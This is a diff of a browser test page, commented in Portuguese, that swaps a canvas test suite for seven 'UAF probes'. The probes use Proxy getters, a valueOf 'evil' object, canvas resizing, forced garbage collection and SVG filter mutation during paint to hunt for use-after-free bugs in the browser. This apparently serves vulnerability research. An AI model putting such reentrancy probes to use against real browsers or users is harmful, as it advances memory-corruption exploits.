-    const svgF = createSVGFilter('ps4uf_11_13381');
-    log(`filtro compartilhado id=${svgF.id}`);
-
-    const canvasA = createCanvas(200, 100);
-    let innerA = null;
-    try {
-      innerA = canvasA.getContext('2d');
-      log(`innerA=${innerA.constructor.name}`);
-      safeSetFilter(innerA, `url(#${svgF.id})`, false);
-      const optsB = new Proxy({ alpha: true }, {
-        get(t, p, r) { log(`getter fired: ${String(p)}`); return Reflect.get(t, p, r); }
-      });
-      const canvasB = createCanvas(200, 100);
-      const innerB = canvasB.getContext('2d', optsB);
-      log(`innerB=${innerB.constructor.name}`);
-      safeSetFilter(innerB, `url(#${svgF.id})`, true);
-      throw new Error('boom_T15_B');
-    } catch (e) {
-      log(`B outer EXC: ${e}`);
-    }
-
-    log('mutando filtro compartilhado (A vivo, B dropado)...');
-    detachCanvas(canvasA); // garante connected=false no post-GC
-    svgF.filter.setAttribute('data-step', 'post-gc');
-    await triggerGC('GC', 1);
-
-    inspect2D('T15 innerA post-GC', innerA, canvasA);
-    log('== T15: Shared SVG filter 2 contexts + drop SYNC END ==');
-
-    log('[T15 async] gc + mutate');
-    await sleep(60);
-    inspect2D('T15 innerA post-async', innerA, canvasA);
-    resetFilter(innerA);
-    destroySVGFilter(svgF);
-    releaseCanvas(canvasA);
-  });
-
-  // ---------- Runner e UI ----------
-  async function runAll() {
-    if (running) return;
-    running = true;
-    stopRequested = false;
-    filterWarned = false;
-    document.getElementById('btnStop').style.display = 'inline-block';
-
-    for (const t of tests) {
-      if (stopRequested) { log('Execução interrompida.', 'warn'); break; }
-      await t();
-      await sleep(1000);
-    }
-
-    log('=== SUITE COMPLETA ===');
-    running = false;
-    document.getElementById('btnStop').style.display = 'none';
-  }
-
-  function inspectAPI() {
-    log('== INSPECT API + DICTIONARY ==');
-    const c2 = createCanvas(10, 10, false);
-    const c2d = c2.getContext('2d');
-    log(`2d ctor=${c2d.constructor.name} filter=${typeof c2d.filter}`);
-    releaseCanvas(c2);
-
-    const cbr = createCanvas(10, 10, false);
-    const br = cbr.getContext('bitmaprenderer');
-    log(`bitmaprenderer ctor=${br ? br.constructor.name : 'null'}`);
-    releaseCanvas(cbr);
-
-    log(`OffscreenCanvas=${typeof OffscreenCanvas}`);
-    log(`createImageBitmap=${typeof createImageBitmap}`);
-    log(`WeakRef=${typeof WeakRef} FinalizationRegistry=${typeof FinalizationRegistry}`);
-  }
-
-  function download(filename, content, type) {
-    const blob = new Blob([content], { type });
-    const a = document.createElement('a');
-    a.href = URL.createObjectURL(blob);
-    a.download = filename;
-    a.click();
-    setTimeout(() => URL.revokeObjectURL(a.href), 1000);
-  }
-
-  document.getElementById('btnInspect').onclick = inspectAPI;
-  document.getElementById('btnRun').onclick = runAll;
-  document.getElementById('btnClear').onclick = () => { logEl.textContent = ''; records.length = 0; filterWarned = false; };
-  document.getElementById('btnStop').onclick = () => { stopRequested = true; log('Solicitação de parada recebida...', 'warn'); };
-
-  document.getElementById('btnTxt').onclick = () => {
-    const txt = records.map(r => r.line).join('\n');
-    download('canvas_suite_log.txt', txt, 'text/plain;charset=utf-8');
   };
+  try {
+    const r = c.getContext('2d', opts);
+    log('P4 getContext(2d) => ' + (r ? r.constructor.name : 'null'));
+  } catch (e) { log('P4 EXC: ' + e); }
+  c.width = 0; c.remove();
+}
 
-  document.getElementById('btnJson').onclick = () => {
-    download('canvas_suite_log.json', JSON.stringify(records, null, 2), 'application/json');
+// Sonda 5: WebGL context attributes dictionary getter reentrante (se WebGL existir)
+function probe5_webgl_attrs_reentrancy() {
+  log('--- P5: getContext(webgl, attrsProxy) getter -> 2d/BitmapRenderer/width=0 ---');
+  const c = makeCanvas(200, 100);
+  let depth = 0;
+  const attrs = new Proxy({}, {
+    get(t, p) {
+      depth++;
+      try {
+        if (depth < 3) c.getContext('2d');
+        const br = c.getContext('bitmaprenderer');
+        if (br) br.transferFromImageBitmap(null);
+        c.width = 0; c.height = 0;
+        c.width = 200; c.height = 100;
+        forceMemoryPressure(1);
+      } catch {}
+      // retorno normal esperado por WebGLContextAttributes
+      if (p === 'powerPreference') return 'default';
+      if (p === 'failIfMajorPerformanceCaveat') return false;
+      return true;
+    }
+  });
+  try {
+    const gl = c.getContext('webgl', attrs) || c.getContext('experimental-webgl', attrs);
+    log('P5 webgl => ' + (gl ? gl.constructor.name : 'null'));
+  } catch (e) { log('P5 EXC: ' + e); }
+  c.width = 0; c.remove();
+}
+
+// Sonda 6: putImageData / setTransform com valueOf reentrante
+function probe6_coercion_methods() {
+  log('--- P6: setTransform/putImageData/fillRect valueOf -> width=0 + mem pressure ---');
+  const c = makeCanvas(200, 100);
+  const ctx = c.getContext('2d');
+  const evil = {
+    valueOf() {
+      c.width = 0; c.height = 0;
+      c.width = 200; c.height = 100;
+      forceMemoryPressure(1);
+      return 0;
+    }
   };
+  try { ctx.setTransform(evil, 0, 0, evil, 0, 0); log('P6 setTransform ok'); } catch(e){ log('P6 setTransform EXC '+e); }
+  try { ctx.fillRect(evil, evil, 50, 50); log('P6 fillRect ok'); } catch(e){ log('P6 fillRect EXC '+e); }
+  try {
+    const img = ctx.createImageData(16, 16);
+    ctx.putImageData(img, evil, evil);
+    log('P6 putImageData ok');
+  } catch(e){ log('P6 putImageData EXC '+e); }
+  c.width = 0; c.remove();
+}
 
-  log('Pronto. Clique em INSPECT API + DICTIONARY ou RUN ALL.');
+// Sonda 7: Filtro SVG via CSS style em <canvas> (já que ctx.filter é undefined)
+async function probe7_css_svg_filter_mutation() {
+  log('--- P7: CSS filter url(#svg) em canvas + mutação/remoção de filtro/feImage ---');
+  const ns = 'http://www.w3.org/2000/svg';
+  const svg = document.createElementNS(ns, 'svg');
+  svg.style.cssText = 'position:fixed;width:0;height:0;left:-9999px';
+  const defs = document.createElementNS(ns, 'defs');
+  const f = document.createElementNS(ns, 'filter');
+  f.id = 'uaf_f';
+  const feImg = document.createElementNS(ns, 'feImage');
+  feImg.setAttribute('result', 'img');
+  const feBlur = document.createElementNS(ns, 'feGaussianBlur');
+  feBlur.setAttribute('stdDeviation', '3');
+  f.appendChild(feImg); f.appendChild(feBlur);
+  defs.appendChild(f); svg.appendChild(defs); document.body.appendChild(svg);
+
+  const c = makeCanvas(200, 100);
+  const ctx = c.getContext('2d');
+  ctx.fillStyle = '#0f0'; ctx.fillRect(0, 0, 100, 50);
+  c.style.filter = 'url(#uaf_f)';
+  await new Promise(r => requestAnimationFrame(r));
+  // muta/remove filtro e redimensiona durante ciclo de pintura
+  f.removeChild(feImg);
+  c.width = 0; c.height = 0;
+  await new Promise(r => requestAnimationFrame(r));
+  svg.remove();
+  c.remove();
+  log('P7 ok');
+}
+
+const probes = [
+  probe1_drawImage_bitmap_close,
+  probe2_drawImage_canvas_resize,
+  probe3_createPattern_close,
+  probe4_getContext_dict_normal_return,
+  probe5_webgl_attrs_reentrancy,
+  probe6_coercion_methods,
+  probe7_css_svg_filter_mutation
+];
+
+let idx = 0;
+document.getElementById('runStep').onclick = async () => {
+  if (idx >= probes.length) { log('Fim das sondas.'); return; }
+  const fn = probes[idx++];
+  try { await fn(); } catch (e) { log('STEP EXC: ' + e); }
+  await sleep(200);
+};
+
+document.getElementById('runAll').onclick = async () => {
+  idx = 0;
+  for (const fn of probes) {
+    try { await fn(); } catch (e) { log('RUN EXC: ' + e); }
+    await sleep(300);
+  }
+  log('=== FIM DAS SONDAS UAF ===');
+};
+
+document.getElementById('clear').onclick = () => { logEl.textContent = ''; };
+log('Pronto. Rode as sondas de UAF (retorno normal em getters/valueOf).');
 })();
 </script>
 </body>
